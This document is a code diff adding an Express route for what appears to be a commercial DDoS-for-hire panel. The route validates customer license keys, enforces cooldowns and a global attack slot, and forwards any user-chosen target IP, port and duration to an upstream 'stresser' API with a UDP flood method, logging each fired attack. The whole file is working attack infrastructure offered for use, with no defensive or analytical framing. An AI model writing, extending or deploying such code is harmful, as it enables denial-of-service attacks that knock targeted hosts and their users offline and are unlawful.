@@ -1,0 +1,189 @@
+/**
+ * /api/fire — ONLINE SLOT + COOLDOWN SYSTEM
+ *
+ * GLOBAL SLOT: Only 1 user can attack at a time across ALL devices.
+ * PER-USER COOLDOWN: After attack ends, that specific user must wait before firing again.
+ *
+ * Flow:
+ *  1. Check user's personal cooldown (cooldown_ends_at)
+ *  2. Check global slot (global_state.slot_locked_until)
+ *  3. Lock the slot for attack duration
+ *  4. Fire upstream stresser
+ *  5. Schedule slot release + user cooldown after attack completes
+ */
+const express = require('express');
+const rateLimit = require('express-rate-limit');
+const { db } = require('../db/database');
+
+const router = express.Router();
+
+const PROVIDER_BASE = 'https://goofystresse.st/api/external/attack';
+const PROVIDER_KEY = process.env.PROVIDER_KEY;  // FIXED C-FIRE-1: No fallback
+const DEFAULT_COOLDOWN = parseInt(process.env.FIRE_COOLDOWN_SECONDS, 10) || 300; // 5 minutes default
+
+// Cap fires from a single IP at 60/min
+const fireLimiter = rateLimit({
+  windowMs: 60 * 1000, max: 60,
+  standardHeaders: true, legacyHeaders: false,
+  message: { ok: false, reason: 'rate_limited' }
+});
+
+// ========== HELPER FUNCTIONS ==========
+
+function getGlobalState(key) {
+  const row = db.prepare("SELECT value FROM global_state WHERE key = ?").get(key);
+  return row ? row.value : null;
+}
+
+function setGlobalState(key, value) {
+  db.prepare(`
+    INSERT INTO global_state (key, value) VALUES (?, ?)
+    ON CONFLICT(key) DO UPDATE SET value = excluded.value
+  `).run(key, value);
+}
+
+function isSlotBusy() {
+  const lockedUntil = getGlobalState('slot_locked_until');
+  if (!lockedUntil) return false;
+  return new Date(lockedUntil) > new Date();
+}
+
+function getSlotRemaining() {
+  const lockedUntil = getGlobalState('slot_locked_until');
+  if (!lockedUntil) return 0;
+  const remaining = Math.ceil((new Date(lockedUntil) - new Date()) / 1000);
+  return Math.max(0, remaining);
+}
+
+function lockSlot(durationSeconds, licenseKey) {
+  const until = new Date(Date.now() + durationSeconds * 1000).toISOString();
+  setGlobalState('slot_locked_until', until);
+  const maskedKey = '***' + licenseKey.slice(-4);
+  setGlobalState('slot_fired_by', maskedKey);
+}
+
+function releaseSlot() {
+  setGlobalState('slot_locked_until', null);
+  setGlobalState('slot_fired_by', null);
+}
+
+function getUserCooldownRemaining(keyValue) {
+  const k = db.prepare('SELECT cooldown_ends_at FROM license_keys WHERE key_value = ?').get(keyValue);
+  if (!k || !k.cooldown_ends_at) return 0;
+  const remaining = Math.ceil((new Date(k.cooldown_ends_at) - new Date()) / 1000);
+  return Math.max(0, remaining);
+}
+
+function setUserCooldown(keyValue, cooldownSeconds) {
+  const until = new Date(Date.now() + cooldownSeconds * 1000).toISOString();
+  db.prepare("UPDATE license_keys SET cooldown_ends_at = ? WHERE key_value = ?")
+    .run(until, keyValue);
+}
+
+// ========== CORE FIRE LOGIC (reusable) ==========
+//
+// Used by both the legacy plaintext GET /api/fire endpoint and the E2E-encrypted
+// dispatcher (routes/x-dispatch.js) which forwards already-authenticated license
+// rows + params through `__internalFire`.
+//
+// Returns a plain JSON object — callers decide how to transport it.
+async function __internalFire(keyRow, params, req) {
+  const keyValue = keyRow?.key_value || params?.key || '';
+  const ip   = (params?.ip   || '').toString().trim();
+  const port = (params?.port || '').toString().trim();
+  const time = (params?.time || '').toString().trim();
+
+  // STEP 1: Validate params
+  if (!keyValue || !ip || !port || !time) {
+    return { ok: false, reason: 'missing_params' };
+  }
+
+  // STEP 2: Re-fetch fresh license row (state may have changed since dispatch)
+  const k = db.prepare(`
+    SELECT id, key_value, status, expires_at, cooldown_ends_at, cooldown_seconds, duration_type
+    FROM license_keys WHERE key_value = ?
+  `).get(keyValue);
+
+  if (!k) return { ok: false, reason: 'invalid_key' };
+  if (k.status === 'revoked') return { ok: false, reason: 'revoked' };
+  if (k.duration_type !== 'lifetime' && new Date(k.expires_at) <= new Date()) {
+    return { ok: false, reason: 'expired' };
+  }
+
+  // STEP 3: Per-user cooldown
+  const userCooldownRemaining = getUserCooldownRemaining(keyValue);
+  if (userCooldownRemaining > 0) {
+    return { ok: false, reason: 'cooldown', cooldown_remaining: userCooldownRemaining };
+  }
+
+  // STEP 4: Global slot
+  if (isSlotBusy()) {
+    return {
+      ok: false,
+      reason: 'slot_busy',
+      slot_remaining: getSlotRemaining(),
+      fired_by: getGlobalState('slot_fired_by')
+    };
+  }
+
+  // STEP 5: LOCK THE SLOT
+  const attackSeconds = Math.max(1, Math.min(parseInt(time, 10) || 60, 3600));
+  lockSlot(attackSeconds, keyValue);
+
+  // STEP 6: Fire the upstream stresser (fire-and-forget)
+  const url = `${PROVIDER_BASE}?key=${encodeURIComponent(PROVIDER_KEY)}` +
+              `&host=${encodeURIComponent(ip)}` +
+              `&port=${encodeURIComponent(port)}` +
+              `&time=${encodeURIComponent(time)}` +
+              `&method=UDPBOT&concurrents=1`;
+
+  const ctrl = new AbortController();
+  const tmo = setTimeout(() => ctrl.abort(), 8000);
+
+  fetch(url, { method: 'GET', signal: ctrl.signal })
+    .then(r => r.text())
+    .then(() => {
+      try {
+        db.prepare(`INSERT INTO api_calls (key_id, key_value, ip, port, duration, upstream_status, ok)
+                    VALUES (?, ?, ?, ?, ?, ?, ?)`)
+          .run(k.id, keyValue, ip, port, time, 200, 1);
+      } catch (_) {}
+    })
+    .catch(() => {
+      try {
+        db.prepare(`INSERT INTO api_calls (key_id, key_value, ip, port, duration, upstream_status, ok)
+                    VALUES (?, ?, ?, ?, ?, ?, ?)`)
+          .run(k.id, keyValue, ip, port, time, 0, 0);
+      } catch (_) {}
+    })
+    .finally(() => clearTimeout(tmo));
+
+  // STEP 7: Release slot + set user cooldown after attack duration
+  setTimeout(() => {
+    releaseSlot();
+    const cooldownSecs = (k.cooldown_seconds && k.cooldown_seconds > 0) ? k.cooldown_seconds : DEFAULT_COOLDOWN;
+    setUserCooldown(keyValue, cooldownSecs);
+    const nowIso = new Date().toISOString();
+    try { db.prepare("UPDATE license_keys SET last_fire_at = ? WHERE id = ?").run(nowIso, k.id); } catch (_) {}
+  }, attackSeconds * 1000);
+
+  // STEP 8: Return success immediately
+  return { ok: true, slot_locked_for: attackSeconds, message: 'attack_fired' };
+}
+
+// ========== ENDPOINT: GET /api/fire?key=KEY&ip=IP&port=PORT&time=TIME ==========
+// Legacy plaintext endpoint — thin wrapper around __internalFire
+router.get('/', fireLimiter, async (req, res) => {
+  const params = {
+    key:  (req.query.key  || '').toString().trim(),
+    ip:   (req.query.ip   || '').toString().trim(),
+    port: (req.query.port || '').toString().trim(),
+    time: (req.query.time || '').toString().trim(),
+  };
+  // For the legacy path we pass null keyRow; __internalFire will look it up.
+  const result = await __internalFire(null, params, req);
+  return res.json(result);
+});
+
+module.exports = router;
+module.exports.__internalFire = __internalFire;
